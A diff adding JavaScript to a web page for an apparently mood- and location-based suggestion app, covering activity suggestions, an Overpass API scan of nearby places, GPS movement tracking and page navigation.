+  if (mood === 'happy' && isClear && timeOfDay === 'morning') {
+    suggestions.push({ icon: '🌳', title: 'Visit a Nearby Park', reason: `You're happy, the sky is clear, and it's morning — perfect for a refreshing walk!`, cat: 'Nature', dist: n.parks > 0 ? '< 500m' : 'Search nearby' });
+  }
+  if (mood === 'sad' && isRain) {
+    suggestions.push({ icon: '☕', title: 'Find a Cozy Cafe', reason: `Rainy weather + reflective mood = perfect for a warm drink and calm atmosphere.`, cat: 'Comfort', dist: n.cafes > 0 ? '< 500m' : 'Search nearby' });
+  }
+  if (mood === 'energetic' && (timeOfDay === 'evening' || timeOfDay === 'afternoon')) {
+    suggestions.push({ icon: '🏋️', title: 'Hit the Gym or Run', reason: `High energy in the ${timeOfDay} — channel it into a workout!`, cat: 'Fitness', dist: 'Nearby' });
+  }
+  if (mood === 'romantic' && (timeOfDay === 'evening' || (w && w.code <= 2))) {
+    suggestions.push({ icon: '🌅', title: 'Find a Scenic Viewpoint', reason: `Romantic mood + beautiful ${timeOfDay} sky — explore a scenic spot nearby.`, cat: 'Experience', dist: 'Explore' });
+  }
+  if (mood === 'calm' && !isRain) {
+    suggestions.push({ icon: '🧘', title: 'Outdoor Meditation Spot', reason: `Calm mood with pleasant weather — find a quiet spot for mindfulness.`, cat: 'Wellness', dist: n.parks > 0 ? '< 500m' : 'Nearby' });
+  }
+  if (mood === 'focused') {
+    suggestions.push({ icon: '📚', title: 'Find a Quiet Workspace', reason: `You're in focus mode — a quiet cafe or library would boost productivity.`, cat: 'Productivity', dist: n.cafes > 0 ? '< 500m' : 'Search' });
+  }
+
+  // Weather-based
+  if (temp > 30) {
+    suggestions.push({ icon: '🧊', title: 'Cool Down Somewhere', reason: `It's ${temp}°C outside — look for shade, cold drinks, or air conditioning.`, cat: 'Comfort', dist: 'Nearby' });
+  }
+  if (temp < 5) {
+    suggestions.push({ icon: '🔥', title: 'Find Warm Shelter', reason: `Only ${temp}°C — warm up at a nearby restaurant or cafe.`, cat: 'Comfort', dist: n.restaurants > 0 ? '< 500m' : 'Nearby' });
+  }
+
+  // Time-based
+  if (timeOfDay === 'morning' && isClear) {
+    suggestions.push({ icon: '🥐', title: 'Grab Breakfast', reason: `Clear morning — start your day with a great breakfast nearby.`, cat: 'Food', dist: n.restaurants > 0 ? '< 500m' : 'Search' });
+  }
+  if (timeOfDay === 'night') {
+    suggestions.push({ icon: '🏠', title: 'Head Home & Relax', reason: `It's nighttime — wind down and rest for tomorrow.`, cat: 'Rest', dist: 'Home' });
+  }
+
+  // Movement-based
+  if (speed > 5) {
+    suggestions.push({ icon: '📸', title: 'Capture the Moment', reason: `You're on the move at ${speed.toFixed(1)} km/h — take photos of interesting spots!`, cat: 'Activity', dist: 'Around you' });
+  }
+
+  // Nearby-based
+  if (n.shops > 3) {
+    suggestions.push({ icon: '🛍', title: 'Shopping District Nearby', reason: `${n.shops} shops detected within 500m — great area for a shopping walk.`, cat: 'Shopping', dist: '< 500m' });
+  }
+
+  // Always add at least 2
+  if (suggestions.length < 2) {
+    suggestions.push({ icon: '🗺', title: 'Explore Your Area', reason: `Discover hidden gems within walking distance of your location.`, cat: 'Discovery', dist: '< 500m' });
+    suggestions.push({ icon: '📊', title: 'Check Environment Stats', reason: `Scan nearby to see cafes, parks, and more around you.`, cat: 'Info', dist: 'Tap Scan' });
+  }
+
+  renderSuggestions(suggestions.slice(0, 4));
+}
+
+function renderSuggestions(suggestions) {
+  const el = $('suggestions-list');
+  el.innerHTML = suggestions.map((s, i) => `
+    <div class="suggestion-card" style="animation-delay:${i * 0.1}s">
+      <div class="sug-icon">${s.icon}</div>
+      <div class="sug-content">
+        <div class="sug-title">${s.title}</div>
+        <div class="sug-reason">${s.reason}</div>
+        <div class="sug-meta"><span>📁 ${s.cat}</span><span>📍 ${s.dist}</span></div>
+      </div>
+    </div>
+  `).join('');
+}
+
+// ===================== NEARBY SCAN (Overpass API) =====================
+async function scanNearby() {
+  const { lat, lng } = STATE.location;
+  if (!lat) { showToast('No GPS data yet', 'error'); return; }
+
+  showToast('Scanning environment...', '');
+  const r = CONFIG.SCAN_RADIUS;
+  const bbox = `${lat - r / 111000},${lng - r / (111000 * Math.cos(lat * Math.PI / 180))},${lat + r / 111000},${lng + r / (111000 * Math.cos(lat * Math.PI / 180))}`;
+
+  const query = `[out:json][timeout:15];(
+    node["amenity"="cafe"](${bbox});
+    node["amenity"="restaurant"](${bbox});
+    node["leisure"="park"](${bbox});
+    way["leisure"="park"](${bbox});
+    node["shop"](${bbox});
+    way["highway"](${bbox});
+  );out body;`;
+
+  try {
+    const res = await fetch(CONFIG.OVERPASS_URL, {
+      method: 'POST',
+      body: 'data=' + encodeURIComponent(query)
+    });
+    const data = await res.json();
+    const elements = data.elements || [];
+
+    // Count
+    let cafes = 0, restaurants = 0, parks = 0, shops = 0, roads = 0;
+
+    // Clear old markers
+    STATE.nearbyMarkers.forEach(m => STATE.map.removeLayer(m));
+    STATE.nearbyMarkers = [];
+
+    elements.forEach(el => {
+      const tags = el.tags || {};
+      const elat = el.lat || (el.center ? el.center.lat : null);
+      const elng = el.lon || (el.center ? el.center.lon : null);
+
+      if (tags.amenity === 'cafe') {
+        cafes++;
+        if (elat) addNearbyMarker(elat, elng, tags.name, 'Cafe', '☕');
+      } else if (tags.amenity === 'restaurant') {
+        restaurants++;
+        if (elat) addNearbyMarker(elat, elng, tags.name, 'Restaurant', '🍽');
+      } else if (tags.leisure === 'park') {
+        parks++;
+        if (elat) addNearbyMarker(elat, elng, tags.name, 'Park', '🌳');
+      } else if (tags.shop) {
+        shops++;
+        if (elat) addNearbyMarker(elat, elng, tags.name, tags.shop, '🛍');
+      } else if (tags.highway) {
+        roads++;
+      }
+    });
+
+    STATE.nearby = { cafes, restaurants, parks, shops, roads };
+    STATE.scans++;
+    updateNearbyUI();
+    generateSuggestions();
+    showToast(`Found ${cafes + restaurants + parks + shops} places nearby!`, 'success');
+    addTimeline('🔍 Environment Scanned', `☕${cafes} 🍽${restaurants} 🌳${parks} 🛍${shops} 🛣${roads}`);
+    $('ps-scans').textContent = STATE.scans;
+  } catch (e) {
+    console.warn('Overpass scan failed:', e);
+    showToast('Scan failed. Try again.', 'error');
+  }
+}
+
+function updateNearbyUI() {
+  const n = STATE.nearby;
+  $('nearby-grid').innerHTML = [
+    { icon: '☕', count: n.cafes, label: 'Cafes' },
+    { icon: '🍽', count: n.restaurants, label: 'Restaurants' },
+    { icon: '🌳', count: n.parks, label: 'Parks' },
+    { icon: '🛍', count: n.shops, label: 'Shops' },
+    { icon: '🛣', count: n.roads, label: 'Roads' },
+    { icon: '📍', count: n.cafes + n.restaurants + n.parks + n.shops, label: 'Total' }
+  ].map(item => `
+    <div class="nearby-card">
+      <div class="nc-icon">${item.icon}</div>
+      <div class="nc-count">${item.count}</div>
+      <div class="nc-label">${item.label}</div>
+    </div>
+  `).join('');
+}
+
+// ===================== MOVEMENT TRACKING =====================
+function startWatchPosition() {
+  if (!navigator.geolocation) return;
+  STATE.movement.watchId = navigator.geolocation.watchPosition(
+    (pos) => {
+      const now = Date.now();
+      if (now - STATE.lastGpsTime < CONFIG.GPS_THROTTLE) return;
+      STATE.lastGpsTime = now;
+
+      const newLat = pos.coords.latitude;
+      const newLng = pos.coords.longitude;
+      const oldLat = STATE.location.lat;
+      const oldLng = STATE.location.lng;
+      const acc = pos.coords.accuracy;
+
+      const dist = oldLat ? haversine(oldLat, oldLng, newLat, newLng) : 0;
+
+      STATE.location.lat = newLat;
+      STATE.location.lng = newLng;
+      STATE.location.accuracy = acc;
+
+      // Update map
+      if (STATE.userMarker) STATE.userMarker.setLatLng([newLat, newLng]);
+      if (STATE.trailLine) STATE.trailLine.addLatLng([newLat, newLng]);
+      $('ms-lat').textContent = newLat.toFixed(4);
+      $('ms-lng').textContent = newLng.toFixed(4);
+      $('ms-acc').textContent = acc ? acc.toFixed(0) + 'm' : '--';
+
+      if (dist > CONFIG.MOVEMENT_THRESHOLD && acc < 50) {
+        STATE.movement.distance += dist;
+        const timeDiff = (now - (STATE.movement.positions.length > 0 ? STATE.movement.positions[STATE.movement.positions.length - 1].time : now)) / 1000;
+        STATE.movement.speed = timeDiff > 0 ? (dist / timeDiff) * 3.6 : 0;
+        STATE.movement.positions.push({ lat: newLat, lng: newLng, time: now });
+
+        updateMovementUI();
+        sendMovementUpdate();
+        addTimeline('🏃 Movement Detected', `+${dist.toFixed(0)}m — Speed: ${STATE.movement.speed.toFixed(1)} km/h`);
+      } else if (dist > 2) {
+        // Small movement, update speed
+        const timeDiff = (now - (STATE.movement.positions.length > 0 ? STATE.movement.positions[STATE.movement.positions.length - 1].time : now)) / 1000;
+        STATE.movement.speed = timeDiff > 0 ? (dist / timeDiff) * 3.6 : 0;
+        STATE.movement.positions.push({ lat: newLat, lng: newLng, time: now });
+        updateMovementUI();
+      }
+    },
+    (err) => console.warn('Watch position error:', err),
+    { enableHighAccuracy: true, maximumAge: 5000, timeout: 10000 }
+  );
+}
+
+function getMovementState() {
+  const speed = STATE.movement.speed;
+  if (speed < 0.5) return 'Stationary';
+  if (speed < 5) return 'Walking';
+  if (speed < 15) return 'Running';
+  if (speed < 50) return 'Cycling';
+  return 'Driving';
+}
+
+function updateMovementUI() {
+  const m = STATE.movement;
+  $('mv-dist').textContent = m.distance >= 1000 ? (m.distance / 1000).toFixed(2) + ' km' : m.distance.toFixed(0) + ' m';
+  $('mv-speed').textContent = m.speed.toFixed(1);
+  const steps = Math.round(m.distance / 0.75);
+  $('mv-steps').textContent = steps;
+  const state = getMovementState();
+  $('mv-state').textContent = state;
+  const dotColors = { 'Stationary': 'var(--text-muted)', 'Walking': 'var(--accent)', 'Running': '#f59e0b', 'Cycling': 'var(--accent-cyan)', 'Driving': '#ef4444' };
+  $('mv-dot').style.background = dotColors[state] || 'var(--accent)';
+  $('ps-distance').textContent = m.distance >= 1000 ? (m.distance / 1000).toFixed(1) + 'km' : m.distance.toFixed(0) + 'm';
+}
+
+// ===================== PAGE NAVIGATION =====================
+function switchPage(page, el) {
+  qsa('.page').forEach(p => p.classList.remove('active'));
+  $('page-' + page).classList.add('active');
+  qsa('.nav-item').forEach(n => n.classList.remove('active'));
+  el.classList.add('active');
+  $('dash-scroll').scrollTop = 0;
+  if (page === 'home' && STATE.map) {
+    setTimeout(() => STATE.map.invalidateSize(), 100);
+  }
+}
+
+// ===================== INIT =====================
+document.addEventListener('DOMContentLoaded', () => {
+  initLoader();
+  // Initial nearby grid
+  updateNearbyUI();
+  generateSuggestions();
+  applyMoodTheme();
+});
+</script>  
+ 
+</body></html>
